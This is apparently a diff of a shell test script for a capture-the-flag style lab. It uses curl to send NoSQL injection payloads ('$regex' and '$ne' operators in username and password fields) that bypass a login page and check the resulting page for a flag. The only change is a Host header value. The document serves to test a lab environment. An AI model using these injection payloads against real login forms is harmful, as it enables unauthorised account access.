@@ -14,11 +14,11 @@ login_with_regex() {
     local headers="$tmp/$label.headers"
     local body="$tmp/$label.body"
     local status
-    status="$(curl -sS -D "$headers" -o "$body" -w '%{http_code}' -c "$jar" -b "$jar" -H 'Host: staging-order.mango.ttp' --data-urlencode 'username=admin' --data-urlencode "password[\$regex]=$pattern" --data-urlencode 'login=login' "$target/")"
+    status="$(curl -sS -D "$headers" -o "$body" -w '%{http_code}' -c "$jar" -b "$jar" -H 'Host: order.ttp' --data-urlencode 'username=admin' --data-urlencode "password[\$regex]=$pattern" --data-urlencode 'login=login' "$target/")"
     if [[ "$expected" == "success" ]]; then
         test "$status" = "302"
         grep -qi '^Location: home.php' "$headers"
-        curl -fsS -b "$jar" -H 'Host: staging-order.mango.ttp' "$target/home.php" | grep -Fq "$web_flag"
+        curl -fsS -b "$jar" -H 'Host: order.ttp' "$target/home.php" | grep -Fq "$web_flag"
     else
         test "$status" = "200"
         ! grep -qi '^Location: home.php' "$headers"
@@ -30,20 +30,20 @@ login_with_regex() {
 ne_jar="$tmp/ne-bypass.cookies"
 ne_headers="$tmp/ne-bypass.headers"
 ne_body="$tmp/ne-bypass.body"
-ne_status="$(curl -sS -D "$ne_headers" -o "$ne_body" -w '%{http_code}' -c "$ne_jar" -b "$ne_jar" -H 'Host: staging-order.mango.ttp' --data-urlencode 'username[$ne]=not-a-user' --data-urlencode 'password[$ne]=not-a-password' --data-urlencode 'login=login' "$target/")"
+ne_status="$(curl -sS -D "$ne_headers" -o "$ne_body" -w '%{http_code}' -c "$ne_jar" -b "$ne_jar" -H 'Host: order.ttp' --data-urlencode 'username[$ne]=not-a-user' --data-urlencode 'password[$ne]=not-a-password' --data-urlencode 'login=login' "$target/")"
 test "$ne_status" = "302"
 grep -qi '^Location: home.php' "$ne_headers"
-curl -fsS -b "$ne_jar" -H 'Host: staging-order.mango.ttp' "$target/home.php" | grep -q 'Under Plantation'
+curl -fsS -b "$ne_jar" -H 'Host: order.ttp' "$target/home.php" | grep -q 'Under Plantation'
 
 # A username-scoped $regex plus password $ne bypass reaches admin
 # deterministically without depending on cursor ordering.
 admin_jar="$tmp/admin-ne.cookies"
 admin_headers="$tmp/admin-ne.headers"
 admin_body="$tmp/admin-ne.body"
-admin_status="$(curl -sS -D "$admin_headers" -o "$admin_body" -w '%{http_code}' -c "$admin_jar" -b "$admin_jar" -H 'Host: staging-order.mango.ttp' --data-urlencode 'username[$regex]=^admin$' --data-urlencode 'password[$ne]=not-a-password' --data-urlencode 'login=login' "$target/")"
+admin_status="$(curl -sS -D "$admin_headers" -o "$admin_body" -w '%{http_code}' -c "$admin_jar" -b "$admin_jar" -H 'Host: order.ttp' --data-urlencode 'username[$regex]=^admin$' --data-urlencode 'password[$ne]=not-a-password' --data-urlencode 'login=login' "$target/")"
 test "$admin_status" = "302"
 grep -qi '^Location: home.php' "$admin_headers"
-curl -fsS -b "$admin_jar" -H 'Host: staging-order.mango.ttp' "$target/home.php" > "$tmp/admin-ne.home"
+curl -fsS -b "$admin_jar" -H 'Host: order.ttp' "$target/home.php" > "$tmp/admin-ne.home"
 grep -q 'Under Plantation' "$tmp/admin-ne.home"
 grep -Fq "$web_flag" "$tmp/admin-ne.home"
 
